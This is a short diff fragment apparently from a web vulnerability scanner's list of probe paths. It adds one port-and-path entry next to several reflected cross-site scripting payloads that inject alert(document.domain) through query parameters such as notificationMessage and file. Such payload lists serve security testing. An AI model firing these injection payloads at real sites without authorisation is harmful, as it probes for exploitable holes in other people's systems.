@@ -725,3 +725,4 @@
 /syncope-console/login?notificationMessage={{str}}%27%2Balert%28document.domain%29%2B%27
 /syncope-enduser/?notificationMessage={{str}}%27%2Balert%28document.domain%29%2B%27
 /?file=__new__{{randstr}}%27-alert(document.domain)-%27
+:4040/jobs/?\
